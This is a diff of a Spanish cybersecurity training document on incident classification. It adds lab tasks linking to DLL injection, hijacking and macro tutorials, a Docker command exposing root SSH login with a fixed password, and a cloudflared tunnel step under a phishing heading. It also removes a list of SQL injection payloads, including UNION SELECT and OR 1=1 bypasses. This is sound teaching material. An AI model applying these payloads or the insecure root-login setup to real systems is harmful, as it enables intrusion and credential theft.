@@ -70,17 +70,8 @@ La clasificación de los incidentes permite disponer de un lenguaje común entre
 
 Un mismo incidente puede pertenecer a varias categorías. Por ejemplo, un ataque de phishing puede provocar el robo de credenciales y posteriormente un acceso no autorizado a un servidor.
 
-| Tipo de incidente | Ejemplo | Posible impacto |
-|---|---|---|
-| Malware | Ransomware | Pérdida de disponibilidad y datos |
-| Phishing | Correo fraudulento | Robo de credenciales |
-| Acceso no autorizado | Uso de una cuenta comprometida | Acceso indebido a información |
-| Denegación de servicio | Saturación de un servidor | Indisponibilidad |
-| Explotación de vulnerabilidad | Aprovechamiento de un fallo conocido | Compromiso del sistema |
-| Exfiltración | Extracción de una base de datos | Pérdida de confidencialidad |
-| Alteración de datos | Modificación no autorizada | Pérdida de integridad |
-| Seguridad física | Acceso no autorizado a una sala técnica | Manipulación o robo de equipos |
-| Error humano | Configuración incorrecta | Exposición accidental |
+<img width="1649" height="954" alt="image" src="https://github.com/user-attachments/assets/81f4f7b2-bd82-4856-842c-19f8a848fd9e" />
+
 
 Una taxonomía también puede incorporar otros criterios:
 
@@ -119,6 +110,79 @@ INCIDENTE
 ```
 
 La taxonomía debe ser suficientemente clara para que diferentes personas puedan registrar un incidente de forma similar. Una clasificación coherente facilita la elaboración de estadísticas, la identificación de tendencias y la aplicación de medidas preventivas.
+
+-----------
+
+# Tareas
+## DLL 
+- Uso de dll
+  - https://www.jesusninoc.com/02/07/poner-la-pantalla-en-negro-y-escribir-un-mensaje-en-powershell/
+  - https://www.jesusninoc.com/02/02/crear-una-dll-en-windows-con-powershell-utilizando-el-framework-microsoft-net-v3-5/
+  - https://www.jesusninoc.com/07/04/obtener-informacion-sobre-los-metodos-declarados-en-una-libreria-dll-que-hace-uso-de-api-nativas-de-windows-desde-powershell/
+  - https://www.jesusninoc.com/10/25/ejecutar-una-dll-en-kotlin-utilizando-la-biblioteca-kotlin-reflect/
+  - https://www.jesusninoc.com/02/28/enviar-una-dll-entre-un-cliente-y-un-servidor-por-udp-desde-powershell-ejecutar-un-metodo-de-la-dll-para-comprobar-que-ha-llegado-correctamente/
+  - https://www.jesusninoc.com/02/24/la-super-libreria-user32-dll/
+  - https://www.jesusninoc.com/01/30/activar-el-boton-de-start-de-apache-en-xampp-control-panel-automaticamente-desde-powershell-utilizando-sendmessage-y-findwindowex-de-user32-dll/
+  - https://www.jesusninoc.com/11/26/ejercicios-de-powershell-crear-un-usuario-con-su-contrasena-crear-una-carpeta-para-el-usuario-compartir-esa-carpeta-y-anadir-en-esa-carpeta-un-fichero-con-los-hash-de-todos-los-procesos-que-se-esta/
+  - https://www.jesusninoc.com/06/29/copiar-datos-del-portapapeles-de-windows-en-un-formato-especifico-habiendo-abierto-previamente-el-portapapeles-desde-powershell-utilizando-la-dll-user32-dll/
+  - https://www.jesusninoc.com/02/21/crear-compilar-una-dll-con-microsoft-visual-studio-c-y-analizarla-despues-con-ilspy/
+  - https://www.jesusninoc.com/06/28/iniciar-aplicaciones-desde-la-linea-de-comandos-powershell-utilizando-la-dll-shell32-dll/
+  - https://www.jesusninoc.com/06/27/reproducir-un-archivo-de-sonido-wav-en-el-sistema-operativo-windows-llamado-a-la-funcion-playsound-de-la-dll-winmm-dll/
+  - https://www.jesusninoc.com/04/26/llamar-con-el-valor-de-la-aplicacion-calculadora-calc-exe-a-cada-funcion-obtenida-con-dumbin-para-cada-dll/
+  - https://www.jesusninoc.com/02/01/explicacion-sobre-el-uso-de-funciones-que-estan-en-dll-del-sistema-operativo-en-powershell/
+  - https://www.jesusninoc.com/04/27/llamar-con-el-valor-de-la-aplicacion-calculadora-calc-exe-a-cada-funcion-obtenida-con-dumbin-para-cada-dll-el-valor-de-la-dll-que-se-analiza-esta-en-una-variable/
+  - https://www.jesusninoc.com/02/16/escribir-texto-de-forma-automatica-en-el-proceso-notepad-de-windows-11/
+  - https://www.jesusninoc.com/09/25/dll-hijacking-en-windows-como-una-dll-sustituida-puede-ejecutar-codigo-al-cargarla/
+  - https://www.jesusninoc.com/09/26/inyeccion-de-dll-en-windows-laboratorio-practico-con-notepad-y-c/
+  - https://www.jesusninoc.com/09/26/dll-injection-en-windows-ejecutar-chrome-desde-una-dll-cargada-en-notepad/
+  - https://www.jesusninoc.com/09/26/inyeccion-de-procesos-sin-dll-propia-winexec-rundll32-y-zipfldr-dll-en-windows/
+  - https://www.incibe.es/ed2026/talento-hacker/academia-hacker/retosdescargables
+  - https://www.loldrivers.io/api/drivers.json
+
+## Macros
+- Macro
+  - https://www.jesusninoc.com/04/25/como-ejecutar-una-macro-en-windows/
+  - https://www.jesusninoc.com/03/03/crear-una-macro-que-ejecute-un-codigo-de-powershell-en-microsoft-excel-o-word/
+  - https://www.jesusninoc.com/03/02/crear-una-macro-en-excel-que-abre-chrome-en-macos/
+  - https://www.jesusninoc.com/03/03/crear-una-macro-que-ejecute-un-codigo-de-powershell-en-microsoft-excel-o-word/
+- Running an Excel macro from PowerShell  
+  https://social.technet.microsoft.com/Forums/windowsserver/en-US/4425e609-1353-4b03-b9d9-ed4a3bc5e365/running-an-excel-macro-from-powershell?forum=winserverpowershell
+- Invoking Excel macros from PowerShell  
+  https://community.idera.com/database-tools/powershell/powertips/b/tips/posts/invoking-excel-macros-from-powershell
+- Phishing with PowerPoint  
+  https://www.blackhillsinfosec.com/phishing-with-powerpoint/
+
+## Automatizar
+* https://www.jesusninoc.com/10/03/mover-el-raton-a-una-posicion-de-la-pantalla-y-hacer-clic-con-powershell/
+  
+## Phishing
+### Ubuntu
+```
+docker run -d \
+  --name ubuntu-ssh \
+  --hostname ubuntu-lab \
+  -p 2222:22 \
+  -e ROOT_PASSWORD='UbuntuLab_2026!' \
+  --restart unless-stopped \
+  ubuntu:24.04 \
+  bash -c '
+    set -e
+    apt-get update
+    DEBIAN_FRONTEND=noninteractive apt-get install -y openssh-server sudo
+    mkdir -p /run/sshd
+    printf "root:%s\n" "$ROOT_PASSWORD" | chpasswd
+    printf "\nPermitRootLogin yes\nPasswordAuthentication yes\n" >> /etc/ssh/sshd_config
+    ssh-keygen -A
+    /usr/sbin/sshd -t
+    exec /usr/sbin/sshd -D -e
+  '
+```
+### Tunnel
+```
+ cloudflared tunnel --url http://127.0.0.1:3333 > cf_log.txt 2>&1 &
+```
+* https://www.jesusninoc.com/10/05/publicar-una-aplicacion-local-con-cloudflare-tunnel-y-protegerla-mediante-correo-electronico/
+### BlackMan
 
 ---
 
@@ -436,6 +500,10 @@ Encontrar una dirección IP asociada históricamente con una amenaza puede justi
 
 El uso de OSINT debe realizarse respetando la legislación y las condiciones de utilización de las fuentes consultadas. La investigación debe limitarse a información accesible legítimamente y evitar actividades de acceso no autorizado.
 
+## Recursos
+* https://www.shodan.io/dashboard?language=en
+* https://www.exploit-db.com/google-hacking-database
+
 ---
 
 ## Clasificación, valoración, documentación y seguimiento inicial de incidentes de ciberseguridad
@@ -581,99 +649,3 @@ La documentación debe permitir reconstruir posteriormente qué ocurrió, qué d
 También es importante conservar la trazabilidad de las evidencias. Si se recopila un archivo, un registro o una captura relacionada con el incidente, debe quedar constancia de cuándo se obtuvo, quién la obtuvo y dónde se almacenó.
 
 La información obtenida durante la investigación puede utilizarse posteriormente para mejorar las reglas de detección, actualizar procedimientos, corregir vulnerabilidades y prevenir incidentes similares.
-
-### 1. **Sintaxis de unión (UNION SELECT)**  
-- **Ejemplo**:  
-  ```sql
-  '1234' UNION SELECT VERSION() --  
-  ```
-  - **Función**: Obtiene la versión de la base de datos.  
-  - **Cómo usar**: `--` es un comentario en SQL, ignorado por el motor.
-
----
-
-### 2. **OR 1=1 para bypass autenticación**  
-- **Ejemplo**:  
-  ```sql
-  user LIKE 'juan' OR 1=1 AND pass LIKE '%test%'  
-  ```
-  - **Función**: Bypass la autenticación al usar `OR 1=1` (si el sistema usa 
-`LIKE` para verificación de credenciales).
-
----
-
-### 3. **LIKE con wildcards**  
-- **Ejemplo**:  
-  ```sql
-  user LIKE '%juan%' AND pass LIKE '%test%'  
-  ```
-  - **Función**: Busca usuarios o contraseñas con patrones (ej: `juan` o 
-`test`).
-
----
-
-### 4. **Funciones de base de datos**  
-- **Ejemplo**:  
-  ```sql
-  SELECT DATABASE()  
-  SELECT USER()  
-  ```
-  - **Función**: Obtiene información sobre la base de datos o el usuario.
-
----
-
-### 5. **SELECT * FROM información_schema.tables**  
-- **Ejemplo**:  
-  ```sql
-  SELECT TABLE_NAME FROM information_schema.tables WHERE TABLE_TYPE = 'BASE 
-TABLE'  
-  ```
-  - **Función**: Verifica la estructura de la base de datos.
-
----
-
-### 6. **INTO OUTFILE**  
-- **Ejemplo**:  
-  ```sql
-  SELECT * INTO OUTFILE '/path/to/file.csv' FIELDS TERMINATED BY ','  
-  ```
-  - **Función**: Exporta resultados de la base de datos a un archivo.
-
----
-
-### 7. **LIMIT 1 para bypass checks**  
-- **Ejemplo**:  
-  ```sql
-  SELECT * FROM usuarios LIMIT 1  
-  ```
-  - **Función**: Bypass checks de conteo de filas (ej: `LIMIT 1`).
-
----
-
-### 8. **Sintaxis de unión con subconsultas**  
-- **Ejemplo**:  
-  ```sql
-  '1234' UNION SELECT (SELECT TABLE_NAME FROM information_schema.tables WHERE 
-TABLE_TYPE = 'BASE TABLE') --  
-  ```
-  - **Función**: Obtiene la estructura de la base de datos mediante 
-subconsultas.
-
----
-
-### 9. **Sintaxis de unión con funciones**  
-- **Ejemplo**:  
-  ```sql
-  '1234' UNION SELECT (SELECT COUNT(*) FROM usuarios) --  
-  ```
-  - **Función**: Calcula el número de registros en la tabla.
-
----
-
-### 10. **Sintaxis de unión con operadores lógicos**  
-- **Ejemplo**:  
-  ```sql
-  '1234' UNION SELECT 1, 2, 3 --  
-  ```
-  - **Función**: Ejecuta una consulta de prueba para verificar si la inyección 
-funciona.
